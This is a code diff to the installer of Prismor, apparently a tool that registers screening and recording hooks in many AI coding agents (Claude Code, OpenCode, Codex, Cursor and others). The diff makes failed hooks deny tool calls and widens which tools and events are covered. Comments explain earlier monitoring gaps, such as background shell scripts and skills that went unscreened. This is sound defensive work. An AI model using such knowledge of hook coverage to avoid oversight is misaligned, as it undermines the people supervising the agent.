+    text = str(path)
+    if not _IS_WINDOWS:
+        return f'"{text}"' if not set(text) & set('$`\\"!') else shlex.quote(text)
+    if powershell:
+        return f'"{text}"' if not set(text) & set('$`"') else "'" + text.replace("'", "''") + "'"
+    # cmd.exe (or Git Bash, for Claude Code): no quoting holds for both.
+    if set(text) & set('%$`"!'):
+        raise ValueError(f"cannot install a hook for a path with shell characters (% $ ` \" !): {text}")
+    return f'"{text}"'
+
+
 def _dispatcher_command(*, repo_root: Path, workspace: Path, agent: str, mode: str, pin_workspace: bool = True, portable: bool = False, shim_home: Optional[Path] = None) -> str:
     if portable:
         return _PORTABLE_TEMPLATE.format(agent=agent, mode=mode)
@@ -1216,8 +1390,10 @@ def _dispatcher_command(*, repo_root: Path, workspace: Path, agent: str, mode: s
     # IDE/agent's hook environment.
     py = sys.executable or "python3"
     shim = _write_dispatch_shim(repo_root, shim_home)
-    ws_flag = f'--workspace "{workspace}" ' if pin_workspace else ""
-    command = f'"{py}" "{shim}" hook-dispatch --agent {agent} {ws_flag}--mode {mode}'
+    ps = _IS_WINDOWS and agent in _POWERSHELL_HOOK_AGENTS
+    q = lambda p: _quote_path(p, powershell=ps)  # noqa: E731
+    ws_flag = f'--workspace {q(workspace)} ' if pin_workspace else ""
+    command = f'{q(py)} {q(shim)} hook-dispatch --agent {agent} {ws_flag}--mode {mode}'
     if _IS_WINDOWS and agent in _POWERSHELL_HOOK_AGENTS:
         return _POWERSHELL_PREFIX + command + _POWERSHELL_SUFFIX
     return command
@@ -1244,10 +1420,14 @@ def _strip_powershell_wrapper(command: str) -> str:
     return command
 
 
+# The background-task tools (Monitor, TaskOutput/TaskStop, SendMessage,
+# Workflow, Cron*/ScheduleWakeup) start, read, steer and stop work that runs
+# after the turn; without them a Monitor's shell script was never screened and
+# a background task appeared only when it finished.
 # `Skill` is how Claude loads a skill. Without it a skill invocation never
 # reaches the hook: per-skill denies cannot fire, and nothing records which
 # third-party instructions a session was running under.
-_CLAUDE_TOOL_MATCHER = "Task|Agent|Skill|Bash|Read|Edit|MultiEdit|Write|WebFetch|WebSearch|mcp__.*"
+_CLAUDE_TOOL_MATCHER = "Task|Agent|Skill|Bash|PowerShell|Read|Grep|Glob|Edit|MultiEdit|Write|NotebookEdit|WebFetch|WebSearch|Monitor|TaskOutput|TaskStop|BashOutput|KillShell|SendMessage|Workflow|ToolSearch|SubagentHandback|CronCreate|CronDelete|ScheduleWakeup|RemoteTrigger|mcp__.*"
 
 
 def _merge_claude(config: Dict[str, Any], command: str, workspace: Path, pin_workspace: bool = True) -> Dict[str, Any]:
@@ -1294,9 +1474,22 @@ def _merge_claude(config: Dict[str, Any], command: str, workspace: Path, pin_wor
         hooks.get("SubagentStop", []),
         {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
     )
-    # Skip "Stop" hook — the payload contains the full assistant response which
-    # exceeds OS argument limits (E2BIG) on long conversations. Stop fires after
-    # all actions are complete so it has no security enforcement value.
+    # SessionEnd: ship the telemetry outbox. Observed events ride the spool to
+    # the heartbeat's 60s tick, which only runs inside a hook, so without this a
+    # session's last events wait for the device's next agent activity. Small
+    # payload (session id + reason), unlike Stop below.
+    hooks["SessionEnd"] = _merge_claude_entries(
+        hooks.get("SessionEnd", []),
+        {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
+    )
+    # Stop / StopFailure: the turn's reply (last_assistant_message) or its API
+    # error, recorded for the session view (replies.py). The payload arrives on
+    # stdin, so a long reply is fine. Recorded only; never blocks or answers.
+    for event_name in ("Stop", "StopFailure"):
+        hooks[event_name] = _merge_claude_entries(
+            hooks.get(event_name, []),
+            {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
+        )
     env = dict(config.get("env", {}))
     if pin_workspace:
         env["PRISMOR_WORKSPACE"] = str(workspace)
@@ -1367,6 +1560,9 @@ _CURSOR_EVENTS = (
     "afterMCPExecution",
     "beforeReadFile",
     "afterFileEdit",
+    # The turn's reply and reasoning, recorded for the session view.
+    "afterAgentResponse",
+    "afterAgentThought",
 )
 
 # Event names older Prismor releases registered. Cursor never had them, so those
@@ -1405,7 +1601,8 @@ def _merge_windsurf(config: Dict[str, Any], command: str, workspace: Path) -> Di
     return {**config, "hooks": hooks}
 
 
-def _strip_claude(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
+def _strip_nested(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
+    """Strip marker commands from Claude-shape entries: {event: [{matcher, hooks: [{command}]}]}."""
     hooks = dict(config.get("hooks", {}))
     removed = False
     for event_name in list(hooks.keys()):
@@ -1421,11 +1618,35 @@ def _strip_claude(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], 
             if filtered:
                 cleaned.append({**entry, "hooks": filtered})
         hooks[event_name] = cleaned
+    return {**config, "hooks": hooks}, removed
+
+
+def _strip_flat(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
+    """Strip marker commands from flat entries: {event: [{command}]}."""
+    hooks = dict(config.get("hooks", {}))
+    removed = False
+    for event_name in list(hooks.keys()):
+        entries = hooks[event_name]
+        if not isinstance(entries, list):
+            continue
+        filtered = [e for e in entries if marker not in e.get("command", "")]
+        if len(filtered) < len(entries):
+            removed = True
+        hooks[event_name] = filtered
+    return {**config, "hooks": hooks}, removed
+
+
+_strip_codex = _strip_grok = _strip_openhands = _strip_qwen = _strip_continue = _strip_goose = _strip_gemini = _strip_nested
+_strip_copilot = _strip_kiro = _strip_crush = _strip_windsurf = _strip_flat
+
+
+def _strip_claude(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
+    stripped, removed = _strip_nested(config, marker)
     env = dict(config.get("env", {}))
     if "PRISMOR_WORKSPACE" in env:
         del env["PRISMOR_WORKSPACE"]
         removed = True
-    return {**config, "hooks": hooks, "env": env}, removed
+    return {**stripped, "env": env}, removed
 
 
 def _strip_cursor(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
@@ -1449,20 +1670,6 @@ def _strip_cursor(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], 
     return {**config, "hooks": hooks}, removed
 
 
-def _strip_windsurf(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        filtered = [e for e in entries if marker not in e.get("command", "")]
-        if len(filtered) < len(entries):
-            removed = True
-        hooks[event_name] = filtered
-    return {**config, "hooks": hooks}, removed
-
-
 # ── OpenCode adapter ──────────────────────────────────────────────────────────
 #
 # OpenCode (https://opencode.ai/docs/plugins/) loads plugins two ways: npm
@@ -1476,8 +1683,6 @@ def _strip_windsurf(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any]
 # .opencode/plugins.json / ~/.config/opencode/plugins.json, a file OpenCode
 # never reads, so the hook never loaded. Install and uninstall now drop that
 # legacy registration.
-
-_OPENCODE_PLUGIN_FILE = "prismor.js"
 
 
 def _legacy_opencode_config_path(scope: str, workspace: Path) -> Path:
@@ -1524,16 +1729,16 @@ import { spawn } from "node:child_process";
 const PRISMOR_COMMAND = __PRISMOR_COMMAND_JSON__;
 
 // Async, so a slow policy check does not freeze OpenCode's event loop (and
-// every other tool call in flight). Resolves null when the hook could not run:
-// the call is then allowed, as with every agent whose hook crashes.
+// every other tool call in flight). A missing hook, a crash, a timeout, or
+// any status other than 0 is a deny. Exit 0 is the only allow.
 function dispatch(payload) {
   return new Promise((resolve) => {
     let child;
     try {
       child = spawn(PRISMOR_COMMAND, { shell: true, stdio: ["pipe", "pipe", "pipe"] });
     } catch (err) {
-      console.warn(`[prismor] hook could not start, call allowed: ${err}`);
-      return resolve(null);
+      console.warn(`[prismor] hook could not start, call denied: ${err}`);
+      return resolve({ status: 1, stderr: String(err) });
     }
     let stdout = "";
     let stderr = "";
@@ -1543,8 +1748,8 @@ function dispatch(payload) {
     child.stdin.on("error", () => {});
     child.on("error", (err) => {
       clearTimeout(timer);
-      console.warn(`[prismor] hook failed, call allowed: ${err}`);
-      resolve(null);
+      console.warn(`[prismor] hook failed, call denied: ${err}`);
+      resolve({ status: 1, stdout: "", stderr: String(err) });
     });
     child.on("close", (status) => {
       clearTimeout(timer);
@@ -1583,8 +1788,8 @@ function appendNote(output, note) {
   else if (Array.isArray(output.content)) output.content.push({ type: "text", text: note });
 }
 
-// OpenCode calls every exported function as a plugin, so export exactly one.
-export const PrismorPlugin = async ({ directory, worktree } = {}) => {
+// OpenCode 1.x (>= 1.3.4) calls server() and uses the hook map it returns.
+async function server({ directory, worktree } = {}) {
   const cwd = directory || worktree || process.cwd();
   const base = (input) => ({
     cwd,
@@ -1597,7 +1802,7 @@ export const PrismorPlugin = async ({ directory, worktree } = {}) => {
     // Throwing here is how OpenCode refuses a call; the tool never runs.
     "tool.execute.before": async (input, output) => {
       const r = await dispatch({ ...base(input), hookEvent: "PreToolUse", toolInput: (output && output.args) || {} });
-      if (r && r.status === 2) throw new Error(r.stderr || "Blocked by Prismor");
+      if (!r || r.status !== 0) throw new Error((r && r.stderr) || "Blocked by Prismor");
     },
     // The call already ran, so never throw: findings about its output (an
     // injected instruction, a leaked secret) go next to that output instead.
@@ -1613,13 +1818,51 @@ export const PrismorPlugin = async ({ directory, worktree } = {}) => {
       else appendNote(output, contextOf(r.stdout));
     },
   };
-};
+}
+
+// OpenCode 2.x calls setup(ctx) instead. Its events carry {tool, sessionID, id,
+// input}, and execute.after a result whose `content` is what the model reads.
+async function setup(ctx) {
+  const cwd = ctx?.location?.directory || process.cwd();
+  const hooks = await server({ directory: cwd });
+  await ctx.tool.hook("execute.before", async (event) => {
+    await hooks["tool.execute.before"](
+      { tool: event.tool, sessionID: event.sessionID, callID: event.id },
+      { args: event.input },
+    );
+  });
+  await ctx.tool.hook("execute.after", async (event) => {
+    if (event.status !== "completed") return;
+    const { content } = event.result || {};
+    const parts = typeof content === "string" ? [{ type: "text", text: content }] : [...(content || [])];
+    const view = { content: parts };
+    const seen = parts.length;
+    await hooks["tool.execute.after"](
+      { tool: event.tool, sessionID: event.sessionID, callID: event.id, args: event.input },
+      view,
+    );
+    if (view.content.length > seen) event.result = { ...event.result, content: view.content };
+  });
+}
+
+// One default object satisfies both loaders. Keep it the only export: older
+// loaders treat every export as a plugin.
+export default { id: __PRISMOR_PLUGIN_ID_JSON__, server, setup };
 """
+
+
+def _opencode_plugin_id(path: Path) -> str:
+    # Global and project installs can both be present and in different modes, so
+    # they must not share an id that OpenCode could collapse into one plugin.
+    is_global = path == Path.home() / ".config" / "opencode" / "plugins" / _OPENCODE_PLUGIN_FILE
+    return "prismor" if is_global else "prismor-project"
 
 
 def _write_opencode_plugin(path: Path, command: str) -> None:
     path.parent.mkdir(parents=True, exist_ok=True)
-    js = _OPENCODE_PLUGIN_JS.replace("__PRISMOR_COMMAND_JSON__", json.dumps(command))
+    js = (_OPENCODE_PLUGIN_JS
+          .replace("__PRISMOR_PLUGIN_ID_JSON__", json.dumps(_opencode_plugin_id(path)))
+          .replace("__PRISMOR_COMMAND_JSON__", json.dumps(command)))
     path.write_text(js, encoding="utf-8")
 
 
@@ -1642,11 +1885,8 @@ def _write_opencode_plugin(path: Path, command: str) -> None:
 # callback returning {"action": "block", "message": ...} vetoes the call.
 #
 # Both send Claude's event names (PreToolUse / PostToolUse / UserPromptSubmit)
-# to hook-dispatch, and exit 2 means block, as for every other agent. A hook
-# that crashes or times out lets the call run (both agents fail open on plugin
-# errors) and logs a warning.
-
-_PLUGIN_DIR_NAME = "prismor"
+# to hook-dispatch. Exit 0 is the only allow. A crash, a timeout, or any
+# other status denies the tool call.
 
 _OPENCLAW_PLUGIN_JS = """\
 "use strict";
@@ -1662,8 +1902,8 @@ function dispatch(payload) {
     try {
       child = spawn(PRISMOR_COMMAND, { shell: true, stdio: ["pipe", "pipe", "pipe"] });
     } catch (err) {
-      console.warn(`[prismor] hook could not start, call allowed: ${err}`);
-      return resolve(null);
+      console.warn(`[prismor] hook could not start, call denied: ${err}`);
+      return resolve({ status: 1, stderr: String(err) });
     }
     let stderr = "";
     const timer = setTimeout(() => child.kill(), 60000);
@@ -1672,8 +1912,8 @@ function dispatch(payload) {
     child.stdin.on("error", () => {});
     child.on("error", (err) => {
       clearTimeout(timer);
-      console.warn(`[prismor] hook failed, call allowed: ${err}`);
-      resolve(null);
+      console.warn(`[prismor] hook failed, call denied: ${err}`);
+      resolve({ status: 1, stderr: String(err) });
     });
     child.on("close", (status) => {
       clearTimeout(timer);
@@ -1699,9 +1939,9 @@ module.exports = {
         toolInput: event.params || {},
         sessionId: sessionOf(ctx),
       });
-      if (r && r.status === 2) {
+      if (!r || r.status !== 0) {
         if (event.toolCallId) blocked.add(event.toolCallId);
-        return { block: true, blockReason: r.stderr || "Blocked by Prismor" };
+        return { block: true, blockReason: (r && r.stderr) || "Blocked by Prismor" };
       }
     });
     api.on("after_tool_call", async (event, ctx) => {
@@ -1767,15 +2007,18 @@ def _dispatch(payload):
         return subprocess.run(PRISMOR_COMMAND, shell=True, input=json.dumps(payload, default=str),
                               capture_output=True, text=True, timeout=60)
     except Exception as exc:
-        _log.warning("prismor hook failed, call allowed: %s", exc)
+        _log.warning("prismor hook failed, call denied: %s", exc)
         return None
 
 
 def _pre_tool_call(tool_name="", args=None, session_id="", **_):
     r = _dispatch({"hookEvent": "PreToolUse", "toolName": tool_name,
                    "toolInput": args or {}, "sessionId": session_id})
-    if r is not None and r.returncode == 2:
-        return {"action": "block", "message": r.stderr.strip() or "Blocked by Prismor"}
+    if r is None or r.returncode != 0:
+        message = "Blocked by Prismor"
+        if r is not None and r.stderr:
+            message = r.stderr.strip() or message
+        return {"action": "block", "message": message}
     return None
 
 
@@ -1863,7 +2106,8 @@ def plugin_load_warning(agent: str, scope: str, workspace: Path, plugin: str = _
             if row is None:
                 return "Hermes does not list the Prismor plugin (hermes plugins list)."
             if row[0] != "enabled":
-                return f"Hermes lists the Prismor plugin as {row[0]}; run: hermes plugins enable {plugin}"
+                state = "not enabled" if row[0] == "not" else row[0]
+                return f"Hermes lists the Prismor plugin as {state}; run: hermes plugins enable {plugin}"
     if agent == "opencode" and shutil.which("opencode"):
         return _opencode_plugin_load_warning(scope, workspace)
     return None
@@ -1871,9 +2115,12 @@ def plugin_load_warning(agent: str, scope: str, workspace: Path, plugin: str = _
 
 def _opencode_plugin_load_warning(scope: str, workspace: Path) -> Optional[str]:
     """OpenCode only logs a plugin that fails to load; it never shows it. So
-    ask it: `opencode debug config` lists every plugin it discovered, and
+    ask it. 1.x: `opencode debug config` lists every plugin it discovered, and
     `debug agent build --print-logs` initialises them and logs
-    `failed to load plugin path=… error="…"` for one that breaks (1.19.2)."""
+    `failed to load plugin path=… error="…"` for one that breaks (1.19.2).
+    2.x: `debug agents --standalone --print-logs` initialises them and logs
+    `loading plugin id=…`, then `failed to load plugin target=…
+    cause="…"` for a broken one (2.4.2). --standalone leaves no server behind."""
     from urllib.parse import unquote, urlparse
     ours = _config_path("opencode", scope, workspace).resolve()
 
@@ -1890,6 +2137,28 @@ def _opencode_plugin_load_warning(scope: str, workspace: Path) -> Optional[str]:
             return path.resolve() == ours
         except (OSError, ValueError):
             return False
+
+    version = _run(["opencode", "--version"])
+    major = re.search(r"\bv?(\d+)\.\d+\.\d+", version.stdout if version else "")
+    if major and int(major.group(1)) >= 2:
+        # 2.x exits without waiting for plugin discovery, so silence can be a
+        # race on a first run: look twice before calling it not loaded.
+        for _ in range(2):
+            proc = _run(["opencode", "debug", "agents", "--standalone", "--print-logs", "--log-level", "info"])
+            if proc is None or proc.returncode != 0:
+                return None
+            seen = False
+            for line in proc.stderr.splitlines():
+                target = re.search(r'\b(?:target|id)=("[^"]*"|\S+)', line)
+                if "plugin" not in line or not target or not _is_ours(target.group(1).strip('"')):
+                    continue
+                if "failed to load plugin" in line:
+                    error = re.search(r'LoadError: (.+?)(?: \(cause|\)\]|"|$)', line)
+                    return f"OpenCode failed to load the Prismor plugin: {error.group(1) if error else line.strip()}"
+                seen = seen or "loading plugin" in line
+            if seen:
+                return None
+        return f"OpenCode does not load the Prismor plugin {ours} (opencode debug agents)."
 
     proc = _run(["opencode", "debug", "config"])
     if proc is None or "{" not in proc.stdout:
@@ -1959,49 +2228,50 @@ def _merge_copilot(config: Dict[str, Any], command: str) -> Dict[str, Any]:
         hooks["UserPromptSubmitted"] = [e for e in hooks["UserPromptSubmitted"] if e.get("command") != command]
         if not hooks["UserPromptSubmitted"]:
             del hooks["UserPromptSubmitted"]
-    for event_name in ["PreToolUse", "PostToolUse", "UserPromptSubmit"]:
+    # Stop carries transcript_path (the session's events.jsonl), where replies.py
+    # reads the turn's reply; no Copilot hook carries the reply itself.
+    for event_name in ["PreToolUse", "PostToolUse", "UserPromptSubmit", "Stop"]:
         hooks[event_name] = _merge_simple_command_entries(hooks.get(event_name, []), command)
     return {**config, "version": config.get("version", 1), "hooks": hooks}
 
 
-def _merge_codex(config: Dict[str, Any], command: str) -> Dict[str, Any]:
+def _merge_nested(
+    config: Dict[str, Any], command: str, events: List[Tuple[str, Optional[str]]], **handler_extra: Any
+) -> Dict[str, Any]:
+    """Register `command` under each (event, matcher) pair, Claude-shape, in order.
+
+    A matcher of None writes an entry with no "matcher" key.
+    """
     hooks = dict(config.get("hooks", {}))
-    hooks["UserPromptSubmit"] = _merge_claude_entries(
-        hooks.get("UserPromptSubmit", []),
-        {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
-    )
-    for event_name in ["PreToolUse", "PermissionRequest", "PostToolUse"]:
-        hooks[event_name] = _merge_claude_entries(
-            hooks.get(event_name, []),
-            {
-                "matcher": "Bash|apply_patch|mcp__.*",
-                "hooks": [{"type": "command", "command": command}],
-            },
-        )
-    # SubagentStop (Codex 0.16x): records the subagent's name and final message
-    # and tells the person what Prismor did inside it. Informational; never blocks.
-    hooks["SubagentStop"] = _merge_claude_entries(
-        hooks.get("SubagentStop", []),
-        {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
-    )
+    for event_name, matcher in events:
+        entry: Dict[str, Any] = {"hooks": [{"type": "command", "command": command, **handler_extra}]}
+        if matcher is not None:
+            entry = {"matcher": matcher, **entry}
+        hooks[event_name] = _merge_claude_entries(hooks.get(event_name, []), entry)
     return {**config, "hooks": hooks}
+
+
+def _merge_codex(config: Dict[str, Any], command: str) -> Dict[str, Any]:
+    tools = "Bash|apply_patch|spawn_agent|collaborationspawn_agent|webrun|mcp__.*"
+    # SubagentStop (Codex 0.16x): records the subagent's name and final message
+    # and tells the person what Prismor did inside it. Stop records the main
+    # agent's reply (last_assistant_message). Informational; never blocks.
+    return _merge_nested(config, command, [
+        ("UserPromptSubmit", "*"), ("PreToolUse", tools), ("PermissionRequest", tools), ("PostToolUse", tools),
+        ("SubagentStop", "*"), ("Stop", "*"),
+    ])
 
 
 def _merge_grok(config: Dict[str, Any], command: str) -> Dict[str, Any]:
-    hooks = dict(config.get("hooks", {}))
-    hooks["UserPromptSubmit"] = _merge_claude_entries(
-        hooks.get("UserPromptSubmit", []),
-        {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
-    )
-    for event_name in ["PreToolUse", "PostToolUse"]:
-        hooks[event_name] = _merge_claude_entries(
-            hooks.get(event_name, []),
-            {
-                "matcher": "Bash|Read|Edit|MultiEdit|Write|WebFetch|WebSearch|mcp__.*",
-                "hooks": [{"type": "command", "command": command}],
-            },
-        )
-    return {**config, "hooks": hooks}
+    # PostToolUse matches every tool ("" in Grok's docs): a named list left the
+    # output of list_dir, grep, monitor and any new tool unrecorded (verified
+    # live, 1.0.5 and 1.0.92). PreToolUse keeps a list: `monitor` is on it
+    # because it runs a shell command. Grok's MCP calls carry the `server__tool` name.
+    return _merge_nested(config, command, [
+        ("UserPromptSubmit", "*"),
+        ("PreToolUse", "Bash|monitor|Read|Edit|MultiEdit|Write|WebFetch|WebSearch|mcp__.*|.+__.+"),
+        ("PostToolUse", ""),
+    ])
 
 
 # Kiro CLI's built-in default agent ("kiro_default") has no on-disk config
@@ -2034,16 +2304,18 @@ def _merge_kiro(config: Dict[str, Any], command: str) -> Dict[str, Any]:
 
 def _merge_crush(config: Dict[str, Any], command: str) -> Dict[str, Any]:
     # Crush's hooks config is a flat dict of event -> list of {name, matcher,
-    # command} entries (no nested "hooks" array like Claude/Codex). Verified
-    # live (2026-07): only PreToolUse is actually dispatched -- there is no
-    # PostToolUse/UserPromptSubmit hook surface in crush v0.86.x despite the
-    # SDK schema exposing a HookConfig type generically. Matcher "" matches
-    # every tool (verified: an empty-matcher rule fired for a non-bash tool).
+    # command} entries (no nested "hooks" array like Claude/Codex). Matcher ""
+    # matches every tool. PostToolUse (v0.99+) carries the tool's output in
+    # tool_response, verified live on v0.102.0, including a shell command that
+    # exited non-zero. v0.86 and v0.98 ignore the key and start normally (0.99+
+    # rejects unknown event names), so it needs no version gate. There is no
+    # prompt-submit event.
     hooks = dict(config.get("hooks", {}))
-    entries = list(hooks.get("PreToolUse", []))
-    if not any(e.get("command") == command for e in entries):
-        entries.append({"name": "prismor", "matcher": "", "command": command})
-    hooks["PreToolUse"] = entries
+    for event_name in ("PreToolUse", "PostToolUse"):
+        entries = list(hooks.get(event_name, []))
+        if not any(e.get("command") == command for e in entries):
+            entries.append({"name": "prismor", "matcher": "", "command": command})
+        hooks[event_name] = entries
     return {**config, "hooks": hooks}
 
 
@@ -2051,33 +2323,30 @@ def _merge_openhands(config: Dict[str, Any], command: str) -> Dict[str, Any]:
     # Same nested {matcher, hooks:[{type, command}]} shape as Claude/Codex.
     # Verified live (2026-07): PreToolUse fires and a non-zero exit blocks the
     # tool call. "*" matches every tool (docs: "*" | exact tool name | /regex/).
-    hooks = dict(config.get("hooks", {}))
-    hooks["PreToolUse"] = _merge_claude_entries(
-        hooks.get("PreToolUse", []),
-        {"matcher": "*", "hooks": [{"type": "command", "command": command, "timeout": 60}]},
+    # PostToolUse carries the observation in tool_response (verified live,
+    # OpenHands CLI 1.16.0).
+    return _merge_nested(
+        config, command, [("PreToolUse", "*"), ("PostToolUse", "*"), ("UserPromptSubmit", None)], timeout=60,
     )
-    hooks["UserPromptSubmit"] = _merge_claude_entries(
-        hooks.get("UserPromptSubmit", []),
-        {"hooks": [{"type": "command", "command": command, "timeout": 60}]},
-    )
-    return {**config, "hooks": hooks}
 
 
 def _merge_qwen(config: Dict[str, Any], command: str) -> Dict[str, Any]:
     # Claude-Code-shaped hooks (nested matcher + hooks[]), but Qwen Code's own
     # tool ids, NOT Claude's ("run_shell_command" not "Bash" -- verified live,
     # a matcher of "Bash" silently never fires). "*" matches every tool.
-    hooks = dict(config.get("hooks", {}))
-    hooks["UserPromptSubmit"] = _merge_claude_entries(
-        hooks.get("UserPromptSubmit", []),
-        {"hooks": [{"type": "command", "command": command}]},
-    )
-    for event_name in ["PreToolUse", "PostToolUse"]:
-        hooks[event_name] = _merge_claude_entries(
-            hooks.get(event_name, []),
-            {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
-        )
-    return {**config, "hooks": hooks}
+    return _merge_nested(config, command, [("UserPromptSubmit", None), ("PreToolUse", "*"), ("PostToolUse", "*")])
+
+
+def _merge_muse(config: Dict[str, Any], command: str, config_path: Path) -> Dict[str, Any]:
+    # Muse Code (Meta) hooks are Claude-shaped (nested matcher + hooks[]),
+    # verified live on muse 0.2.1 for both <repo>/.muse/hooks.json and the
+    # `hooks` block of ~/.config/muse/settings.json. Tool ids are Muse's own
+    # (bash, read_file, edit_file, ...), so match everything.
+    config = _merge_qwen(config, command)
+    if config_path.name == "settings.json":
+        # Muse refuses to start when settings.json lacks schema_version 1.
+        config.setdefault("schema_version", 1)
+    return config
 
 
 def _merge_continue(config: Dict[str, Any], command: str) -> Dict[str, Any]:
@@ -2090,20 +2359,8 @@ def _merge_continue(config: Dict[str, Any], command: str) -> Dict[str, Any]:
     # not harmful, if the headless bug is present) but never assume this is
     # actually enforcing anything without checking `cn` in the target
     # environment first. See AGENT_INTEGRATIONS.md.
-    hooks = dict(config.get("hooks", {}))
-    hooks["UserPromptSubmit"] = _merge_claude_entries(
-        hooks.get("UserPromptSubmit", []),
-        {"matcher": "*", "hooks": [{"type": "command", "command": command}]},
-    )
-    for event_name in ["PreToolUse", "PostToolUse"]:
-        hooks[event_name] = _merge_claude_entries(
-            hooks.get(event_name, []),
-            {
-                "matcher": "Bash|Read|Edit|MultiEdit|Write|Fetch|Search",
-                "hooks": [{"type": "command", "command": command}],
-            },
-        )
-    return {**config, "hooks": hooks}
+    tools = "Bash|Read|Edit|MultiEdit|Write|Fetch|Search"
+    return _merge_nested(config, command, [("UserPromptSubmit", "*"), ("PreToolUse", tools), ("PostToolUse", tools)])
 
 
 def _merge_goose(config: Dict[str, Any], command: str, plugin_dir: Path) -> Dict[str, Any]:
@@ -2116,6 +2373,9 @@ def _merge_goose(config: Dict[str, Any], command: str, plugin_dir: Path) -> Dict
     # matcher of "developer__shell" silently never fires. ".*" matches every
     # tool and is what's used here to avoid depending on that undocumented
     # exact name for coverage.
+    # PostToolUse is deliberately not registered: it fires, but its payload has
+    # no output (v1.61.1 declares HookContext.tool_output and never sets it;
+    # verified live), so it would only record each call a second time.
     plugin_dir.mkdir(parents=True, exist_ok=True)
     manifest_path = plugin_dir / "plugin.json"
     if not manifest_path.exists():
@@ -2127,172 +2387,7 @@ def _merge_goose(config: Dict[str, Any], command: str, plugin_dir: Path) -> Dict
             + "\n",
             encoding="utf-8",
         )
-    hooks = dict(config.get("hooks", {}))
-    hooks["PreToolUse"] = _merge_claude_entries(
-        hooks.get("PreToolUse", []),
-        {"matcher": ".*", "hooks": [{"type": "command", "command": command, "timeout": 15}]},
-    )
-    hooks["UserPromptSubmit"] = _merge_claude_entries(
-        hooks.get("UserPromptSubmit", []),
-        {"hooks": [{"type": "command", "command": command, "timeout": 15}]},
-    )
-    return {**config, "hooks": hooks}
-
-
-def _strip_copilot(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        filtered = [e for e in entries if marker not in e.get("command", "")]
-        if len(filtered) < len(entries):
-            removed = True
-        hooks[event_name] = filtered
-    return {**config, "hooks": hooks}, removed
-
-
-def _strip_codex(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        cleaned = []
-        for entry in entries:
-            inner_hooks = entry.get("hooks", [])
-            filtered = [h for h in inner_hooks if marker not in h.get("command", "")]
-            if len(filtered) < len(inner_hooks):
-                removed = True
-            if filtered:
-                cleaned.append({**entry, "hooks": filtered})
-        hooks[event_name] = cleaned
-    return {**config, "hooks": hooks}, removed
-
-
-def _strip_grok(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        cleaned = []
-        for entry in entries:
-            inner_hooks = entry.get("hooks", [])
-            filtered = [h for h in inner_hooks if marker not in h.get("command", "")]
-            if len(filtered) < len(inner_hooks):
-                removed = True
-            if filtered:
-                cleaned.append({**entry, "hooks": filtered})
-        hooks[event_name] = cleaned
-    return {**config, "hooks": hooks}, removed
-
-
-def _strip_kiro(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        filtered = [e for e in entries if marker not in e.get("command", "")]
-        if len(filtered) < len(entries):
-            removed = True
-        hooks[event_name] = filtered
-    return {**config, "hooks": hooks}, removed
-
-
-def _strip_crush(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        filtered = [e for e in entries if marker not in e.get("command", "")]
-        if len(filtered) < len(entries):
-            removed = True
-        hooks[event_name] = filtered
-    return {**config, "hooks": hooks}, removed
-
-
-def _strip_openhands(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        cleaned = []
-        for entry in entries:
-            inner_hooks = entry.get("hooks", [])
-            filtered = [h for h in inner_hooks if marker not in h.get("command", "")]
-            if len(filtered) < len(inner_hooks):
-                removed = True
-            if filtered:
-                cleaned.append({**entry, "hooks": filtered})
-        hooks[event_name] = cleaned
-    return {**config, "hooks": hooks}, removed
-
-
-def _strip_qwen(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
-    removed = False
-    for event_name in list(hooks.keys()):
-        entries = hooks[event_name]
-        if not isinstance(entries, list):
-            continue
-        cleaned = []
-        for entry in entries:
-            inner_hooks = entry.get("hooks", [])
-            filtered = [h for h in inner_hooks if marker not in h.get("command", "")]
-            if len(filtered) < len(inner_hooks):
-                removed = True
-            if filtered:
-                cleaned.append({**entry, "hooks": filtered})
-        hooks[event_name] = cleaned
-    return {**config, "hooks": hooks}, removed
-
-
-def _strip_continue(config: Dict[str, Any], marker: str) -> tuple[Dict[str, Any], bool]:
-    hooks = dict(config.get("hooks", {}))
